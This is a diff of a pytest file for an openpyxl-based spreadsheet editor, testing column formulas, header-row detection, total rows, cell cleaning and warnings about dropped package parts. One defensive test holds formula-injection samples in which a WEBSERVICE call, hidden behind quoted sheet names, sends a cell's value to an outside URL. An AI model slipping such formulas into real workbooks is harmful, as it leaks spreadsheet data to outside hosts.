@@ -68,8 +68,10 @@ def test_a_total_column_is_a_formula_on_every_row_and_nothing_else_changes():
     assert notes["B2"].value == "=SUM(Budget!B2:B4)" and notes["C3"].number_format == "0.0%"
     assert notes.column_dimensions["A"].width == 42
     assert result.summaries == [
-        "Sheet “Budget”: add column E “Total” with the formula =B2+C2+D2 (adjusted for each row) in rows 2–4"
+        "Sheet “Budget”: add column E “Total” with the formula =B2+C2+D2 on row 2 and the same for each row's own "
+        "cells in rows 2–4"
     ]
+    assert result.header_row == 1 and result.columns == ["A “Item”", "B “Personnel”", "C “Fringe”", "D “Travel”"]
     assert [(c.cell, c.before, c.after, c.kind) for c in result.cells] == [
         ("E1", "", "Total", "value"), ("E2", "", "=B2+C2+D2", "formula"),
         ("E3", "", "=B3+C3+D3", "formula"), ("E4", "", "=B4+C4+D4", "formula"),
@@ -241,7 +243,7 @@ def test_a_total_row_sums_the_rows_above_and_keeps_their_format():
     ws = book["Budget"]
     assert (ws["A5"].value, ws["B5"].value, ws["C5"].value, ws["D5"].value) == ("Total", "=SUM(B2:B4)", None, "=SUM(D2:D4)")
     assert ws["B5"].number_format == '"$"#,##0'
-    assert "add a row 5 “Total” with =SUM() of rows 2–4" in result.summaries[0]
+    assert "add row 5 “Total” with =SUM() of rows 2–4" in result.summaries[0]
     assert any("already a total or subtotal" in note for note in result.notes)
     _result, book = _edit(out.getvalue(), SheetEdit(op="add_total_row", column="Fringe", function="average", label="Mean"))
     assert (book["Budget"]["A5"].value, book["Budget"]["C5"].value) == ("Mean", "=AVERAGE(C2:C4)")
@@ -267,9 +269,13 @@ def test_nothing_is_returned_when_any_operation_fails():
     assert str(error).startswith("Operation 2 (format_column): There is no column “Missing”")
 
 
-def test_the_header_row_is_found_below_a_title_or_given():
+def test_a_header_row_below_a_title_is_asked_for_and_then_used():
     data = _book(title_row=True, notes=False)
-    result, wb = _edit(data, SheetEdit(op="add_column", header="Total", formula="={Personnel}+{Fringe}"))
+    asked = _error(data, SheetEdit(op="add_column", header="Total", formula="={Personnel}+{Fringe}"))
+    assert "Which row of sheet “Budget” holds the column names is not certain" in str(asked)
+    assert "text in the rows above it" in str(asked) and "Pass header_row" in asked.hint
+    assert "row 1: FY26 budget request; row 3: Item | Personnel | Fringe | Travel" in asked.hint
+    result, wb = _edit(data, SheetEdit(op="add_column", header="Total", formula="={Personnel}+{Fringe}"), header_row=3)
     assert result.header_row == 3 and wb["Budget"]["E3"].value == "Total" and wb["Budget"]["E4"].value == "=B4+C4"
     assert wb["Budget"]["A1"].value == "FY26 budget request"
     forced, wb = _edit(data, SheetEdit(op="add_column", header="Flag", value="x"), header_row=4)
@@ -316,7 +322,7 @@ def test_limits_on_operations_sheet_size_cells_changed_and_file_size(monkeypatch
     assert "too large to edit here: 4 rows by 4 columns" in str(too_large)
     monkeypatch.setattr(se, "MAX_SHEET_ROWS", 20_000)
     monkeypatch.setattr(se, "MAX_SHEET_COLUMNS", 4)
-    assert "already has 4 columns; the limit is 4" in str(_error(data, op))
+    assert "already has 4 columns, the most chat can edit" in str(_error(data, op))
     monkeypatch.setattr(se, "MAX_SHEET_COLUMNS", 200)
     monkeypatch.setattr(se, "MAX_UNPACKED_BYTES", 100)
     assert "too large to edit here once unpacked" in str(_error(data, op))
@@ -366,3 +372,268 @@ def test_renaming_the_header_of_an_excel_table_renames_the_tables_column_too():
     assert "Cell B1 is the header of a table column" in str(cleared)
     formula = _error(out.getvalue(), SheetEdit(op="set_cells", cells=[CellWrite(cell="B1", formula="=1+1")]))
     assert "cannot hold a formula" in str(formula)
+
+
+# ---------------------------------------------------------------------------
+# What the card shows is what is saved (review of #1328)
+# ---------------------------------------------------------------------------
+
+
+def _save(wb) -> bytes:
+    out = io.BytesIO()
+    wb.save(out)
+    return out.getvalue()
+
+
+@pytest.mark.parametrize("formula", ["=B2+C2", "={Personnel}+C2", "=SUM(B2:D2)", "=$B2*2", "=Notes!C3*{Personnel}"])
+def test_a_column_formula_that_names_this_rows_cells_by_address_is_refused(formula):
+    # =B2+C2 would be written unchanged on every row, each showing row 2's result.
+    error = _error(_book(), SheetEdit(op="add_column", header="Total", formula=formula))
+    assert "by its address" in str(error) and "the same on all of them" in str(error)
+    assert "{Personnel}" in error.hint and "$B$1" in error.hint
+    error = _error(_book(), SheetEdit(op="fill_column", column="Travel", formula=formula))
+    assert "by its address" in str(error)
+
+
+def test_a_column_formula_with_fixed_cells_says_it_is_the_same_on_every_row():
+    result, wb = _edit(_book(), SheetEdit(op="add_column", header="Rate", formula="=Notes!$C$3*2"))
+    assert [wb["Budget"][f"E{r}"].value for r in (2, 3, 4)] == ["=Notes!$C$3*2"] * 3
+    assert "with the same formula =Notes!$C$3*2 on every row in rows 2–4" in result.summaries[0]
+    result, wb = _edit(_book(), SheetEdit(op="add_column", header="Fringe rate", formula="={Fringe}/{Personnel}*B$2"))
+    assert [wb["Budget"][f"E{r}"].value for r in (2, 3)] == ["=C2/B2*B$2", "=C3/B3*B$2"]
+    assert "on row 2 and the same for each row's own cells" in result.summaries[0]
+    # A single cell may name any cell.
+    _result, wb = _edit(_book(), SheetEdit(op="set_cells", cells=[CellWrite(cell="F2", formula="=B2+C2")]))
+    assert wb["Budget"]["F2"].value == "=B2+C2"
+
+
+def test_braces_inside_quoted_text_are_left_as_text():
+    _result, wb = _edit(_book(), SheetEdit(op="add_column", header="Label", formula='="{Item}: "&{Item}'))
+    assert [wb["Budget"][f"E{r}"].value for r in (2, 3)] == ['="{Item}: "&A2', '="{Item}: "&A3']
+
+
+def test_a_title_above_the_table_is_never_taken_for_the_header():
+    # Review: "Prepared by | J. Doe" in row 1 was read as the header, so the
+    # new header went into C1 and a value into the real header row.
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    ws.title = "Budget"
+    ws["A1"], ws["B1"] = "Prepared by", "J. Doe"
+    ws.append([])
+    ws.append(["Item", "Amount"])
+    ws.append(["a", 1])
+    ws.append(["b", 2])
+    data = _save(wb)
+    asked = _error(data, SheetEdit(op="add_column", header="Status", value="ok"))
+    assert "not certain" in str(asked) and "row 1 looks like it, but the row under it is empty" in str(asked)
+    assert "row 3: Item | Amount" in asked.hint
+    result, book = _edit(data, SheetEdit(op="add_column", header="Status", value="ok"), header_row=3)
+    assert (book["Budget"]["C1"].value, book["Budget"]["C3"].value, book["Budget"]["C4"].value) == (None, "Status", "ok")
+    assert result.header_row == 3 and result.columns == ["A “Item”", "B “Amount”"]
+
+
+@pytest.mark.parametrize("rows,said", [
+    ([["Name", "Amount", 2024], ["a", 1, 2]], "holds numbers or dates as well as names"),
+    ([["Name", None, "Amount"], ["a", 5, 1]], "column B has values under it but no name"),
+])
+def test_a_header_row_that_is_not_plainly_one_is_asked_for(rows, said):
+    wb = openpyxl.Workbook()
+    for row in rows:
+        wb.active.append(row)
+    assert said in str(_error(_save(wb), SheetEdit(op="add_column", header="x", value=1), sheet=None))
+
+
+def test_a_header_row_the_apps_own_reading_disagrees_with_is_asked_for():
+    op = SheetEdit(op="add_column", header="x", value=1)
+    expected = {"Budget": ["Line", "Personnel", "Fringe", "Travel"]}
+    with pytest.raises(EditError) as raised:
+        apply_edits(_book(), [op], sheet="Budget", expected_headers=expected)
+    assert "when Vandalizer read this file it took the column names to be “Line”" in str(raised.value)
+    same = {"budget": ["Item", "Personnel", "Fringe", "Travel"], "Notes": ["anything"]}
+    assert apply_edits(_book(), [op], sheet="Budget", expected_headers=same).header_row == 1
+
+
+def test_a_duplicate_table_column_name_is_refused_on_set_cells():
+    from openpyxl.worksheet.table import Table
+
+    wb = openpyxl.load_workbook(io.BytesIO(_book(notes=False)))
+    wb.active.add_table(Table(displayName="Costs", ref="A1:D4"))
+    data = _save(wb)
+    error = _error(data, SheetEdit(op="set_cells", cells=[CellWrite(cell="B1", value="fringe")]))
+    assert "already has a column named “fringe”" in str(error)
+    _result, book = _edit(data, SheetEdit(op="set_cells", cells=[CellWrite(cell="B1", value="Salary")]))
+    assert [c.name for c in book.active.tables["Costs"].tableColumns][1] == "Salary"
+
+
+def test_an_array_formula_is_described_not_shown_as_an_object():
+    from openpyxl.worksheet.formula import ArrayFormula
+
+    wb = openpyxl.load_workbook(io.BytesIO(_book(notes=False)))
+    wb.active["F2"] = ArrayFormula("F2:F3", "=B2:B3*2")
+    result, _wb = _edit(_save(wb), SheetEdit(op="set_cells", cells=[CellWrite(cell="F2", value=1)]), header_row=1)
+    change = result.cells[0]
+    assert change.before == "array formula =B2:B3*2 over F2:F3" and "object at" not in change.before
+    assert change.flag == "this replaces an array formula that fills several cells"
+
+
+def test_title_case_raises_lowercase_words_only_and_upper_keeps_the_length():
+    data = _book([("mcdonald's", 1, 1, 1), ("NSF grant", 1, 1, 1), ("anne-marie", 1, 1, 1), ("ßtraße", 1, 1, 1)], notes=False)
+    _result, wb = _edit(data, SheetEdit(op="clean_column", column="Item", clean=["title"]))
+    # str.title() gave "Mcdonald'S" and "Nsf Grant"; a word already holding a capital is left as written.
+    assert [wb["Budget"][f"A{r}"].value for r in range(2, 6)] == ["Mcdonald's", "NSF Grant", "Anne-Marie", "ßtraße"]
+    _result, wb = _edit(data, SheetEdit(op="clean_column", column="Item", clean=["upper"]))
+    # "ß".upper() is "SS": a cleaned cell never changes length.
+    assert [wb["Budget"][f"A{r}"].value for r in range(2, 6)] == ["MCDONALD'S", "NSF GRANT", "ANNE-MARIE", "ßTRAßE"]
+
+
+def test_to_number_flags_what_changes_meaning_and_leaves_long_digit_strings_as_text():
+    data = _book([("a", "(500)", 1, 1), ("b", "12%", 1, 1), ("c", "1234567890123456", 1, 1), ("d", "1.50", 1, 1)], notes=False)
+    result, wb = _edit(data, SheetEdit(op="clean_column", column="Personnel", clean=["to_number"]))
+    ws = wb["Budget"]
+    assert [ws[f"B{r}"].value for r in range(2, 6)] == [-500, 0.12, "1234567890123456", 1.5]
+    assert ws["B5"].number_format == "0.00"
+    # The cells whose meaning changes come first, so they are on the card.
+    assert [(c.cell, c.flag) for c in result.cells[:2]] == [
+        ("B2", "written in brackets: read as a negative number"),
+        ("B3", "a percentage: stored as a fraction and shown as a percentage"),
+    ]
+    assert [(c.cell, c.kind, c.flag) for c in result.attention] == [("B4", "unchanged", "not a number: left as text")]
+
+
+def test_text_with_mixed_formatting_is_left_as_it_is_and_shown():
+    from openpyxl.cell.rich_text import CellRichText, TextBlock
+    from openpyxl.cell.text import InlineFont
+
+    wb = openpyxl.load_workbook(io.BytesIO(_book(notes=False)))
+    wb.active["A2"] = CellRichText(["  Sala", TextBlock(InlineFont(b=True), "ries  ")])
+    wb.active["A3"] = " Students "
+    result, book = _edit(_save(wb), SheetEdit(op="clean_column", column="Item", clean=["trim"]))
+    assert [c.cell for c in result.cells] == ["A3"]
+    assert [(c.cell, c.flag) for c in result.attention] == [("A2", "text with mixed formatting (part bold or coloured): left as it is")]
+    kept = openpyxl.load_workbook(io.BytesIO(result.data), rich_text=True).active["A2"].value
+    assert type(kept).__name__ == "CellRichText" and str(kept) == "  Salaries  "
+
+
+def test_a_total_row_never_puts_its_label_in_a_column_of_numbers_and_notes_numbers_stored_as_text():
+    wb = openpyxl.Workbook()
+    wb.active.append(["Year", "Amount"])
+    wb.active.append([2024, 5])
+    wb.active.append([2025, "7"])
+    # Header row 1 holds text only; Year is a column of numbers.
+    result, book = _edit(_save(wb), SheetEdit(op="add_total_row", columns=["Amount"]), sheet=None)
+    assert (book.active["A4"].value, book.active["B4"].value) == (None, "=SUM(B2:B3)")
+    assert any("no “Total” label" in note for note in result.notes)
+    assert any("1 number stored as text (first in B3); SUM leaves it out" in note for note in result.notes)
+    assert [(c.cell, c.flag) for c in result.attention] == [("B3", "a number stored as text: left out of the sum")]
+
+
+def test_operation_errors_after_the_first_change_carry_their_number_even_at_the_column_limit(monkeypatch):
+    monkeypatch.setattr(se, "MAX_SHEET_COLUMNS", 5)
+    error = _error(_book(), SheetEdit(op="add_column", header="E", value=1), SheetEdit(op="add_column", header="F", value=1))
+    assert str(error).startswith("Operation 2 (add_column): The sheet already has 5 columns")
+
+
+def test_a_workbook_too_large_on_a_sheet_not_being_edited_is_refused_before_it_is_opened(monkeypatch):
+    monkeypatch.setattr(se, "MAX_WORKBOOK_CELLS", 10)
+    error = _error(_book(), SheetEdit(op="add_column", header="x", value=1))
+    assert "holds 19 cells across its sheets; chat edits workbooks of up to 10" in str(error)
+
+
+def _with_parts(data: bytes, parts: dict[str, bytes]) -> bytes:
+    out = io.BytesIO()
+    with zipfile.ZipFile(io.BytesIO(data)) as source, zipfile.ZipFile(out, "w") as target:
+        for item in source.infolist():
+            target.writestr(item, source.read(item.filename))
+        for name, body in parts.items():
+            target.writestr(name, body)
+    return out.getvalue()
+
+
+def test_every_package_part_openpyxl_does_not_write_back_is_named():
+    parts = {
+        "xl/threadedComments/threadedComment1.xml": b"<x/>", "xl/connections.xml": b"<x/>",
+        "xl/queryTables/queryTable1.xml": b"<x/>", "xl/metadata.xml": b"<x/>", "xl/model/item.data": b"x",
+        "customXml/item1.xml": b"<x/>", "xl/ctrlProps/ctrlProp1.xml": b"<x/>", "xl/activeX/activeX1.xml": b"<x/>",
+        "xl/embeddings/oleObject1.bin": b"x", "xl/printerSettings/printerSettings1.bin": b"x",
+        "xl/customProperty1.bin": b"x",
+    }
+    result, _wb = _edit(_with_parts(_book(), parts), SheetEdit(op="add_column", header="x", value=1))
+    (warning,) = result.warnings
+    for said in ("threaded comments", "data connections", "dynamic-array formulas", "a data model", "custom XML data",
+                 "form controls", "embedded objects", "printer settings", "1 other part this editor does not know "
+                 "(xl/customProperty1.bin)"):
+        assert said in warning
+    assert warning.endswith("which will be missing in the edited copy. The original file is kept.")
+
+
+def test_a_comment_is_kept_without_a_warning():
+    from openpyxl.comments import Comment
+
+    wb = openpyxl.load_workbook(io.BytesIO(_book(notes=False)))
+    wb.active["A2"].comment = Comment("check this", "me")
+    result, book = _edit(_save(wb), SheetEdit(op="add_column", header="x", value=1))
+    assert result.warnings == [] and book.active["A2"].comment.text == "check this"
+
+
+@pytest.mark.parametrize("formula", [
+    """='a"b'!A1&WEBSERVICE(A2)&'c"d'!A1""",
+    """='a"b'!A1&WEBSERVICE("http://e/"&A2)&'c"d'!A1""",
+    """='a""d'!A1&HYPERLINK("x")""",
+])
+def test_a_quoted_sheet_name_cannot_hide_a_function_in_what_looks_like_text(formula):
+    # Review: with a sheet named a""d, reading the strings before the sheet
+    # names took "b'!A1&WEBSERVICE(A2)&'c" for one string.
+    with pytest.raises(EditError):
+        check_formula(formula, ['a"b', 'c"d', 'a""d', "Budget"])
+
+
+def cached_book() -> bytes:
+    """A workbook as Excel saves it: two formulas with their results stored.
+
+    The reader's own engine works =SUMPRODUCT(--(B2:B3>5),B2:B3) out as 0,
+    where Excel stored 30.
+    """
+    import re
+
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    ws.title = "Data"
+    ws.append(["Item", "Amt", "Calc"])
+    ws.append(["a", 10, "=SUMPRODUCT(--(B2:B3>5),B2:B3)"])
+    ws.append(["b", 20, "=B3*2"])
+    out = io.BytesIO()
+    with zipfile.ZipFile(io.BytesIO(_save(wb))) as source, zipfile.ZipFile(out, "w") as target:
+        for item in source.infolist():
+            body = source.read(item.filename)
+            if item.filename == "xl/worksheets/sheet1.xml":
+                text = body.decode()
+                for ref, value in (("C2", 30), ("C3", 40)):
+                    text = re.sub(rf'(<c r="{ref}"[^>]*><f>[^<]*</f>)<v\s*/?>(</v>)?', rf"\g<1><v>{value}</v>", text)
+                body = text.encode()
+            target.writestr(item, body)
+    return out.getvalue()
+
+
+def test_the_reading_check_lists_untouched_formulas_the_reader_will_read_differently():
+    original = cached_book()
+    result = apply_edits(original, [SheetEdit(op="add_column", header="Twice", formula="={Amt}*2")], sheet="Data")
+    assert result.formulas_before == 2 and result.formulas_after == 4
+    assert any("already has 2 formulas. Their saved results are not kept" in note for note in result.notes)
+
+    def evaluate(path):  # what the reader's engine makes of the edited copy
+        return {("DATA", "C2"): 0, ("DATA", "C3"): 40, ("DATA", "D2"): 20, ("DATA", "D3"): 40}
+
+    check = se.reading_differences(original, result.data, "Data", {c.cell for c in result.cells}, evaluate)
+    assert check["compared"] == 2 and check["total"] == 1
+    assert check["differences"] == [{"sheet": "Data", "cell": "C2", "formula": "=SUMPRODUCT(--(B2:B3>5),B2:B3)",
+                                     "before": "30", "after": "0"}]
+
+
+def test_the_reading_check_uses_the_apps_own_formula_engine():
+    from app.services.document_readers import _evaluate_xlsx_formulas
+
+    original = cached_book()
+    result = apply_edits(original, [SheetEdit(op="add_column", header="Twice", formula="={Amt}*2")], sheet="Data")
+    check = se.reading_differences(original, result.data, "Data", {c.cell for c in result.cells}, _evaluate_xlsx_formulas)
+    assert [(d["cell"], d["before"]) for d in check["differences"]] == [("C2", "30")]
+    assert check["differences"][0]["after"] != "30"
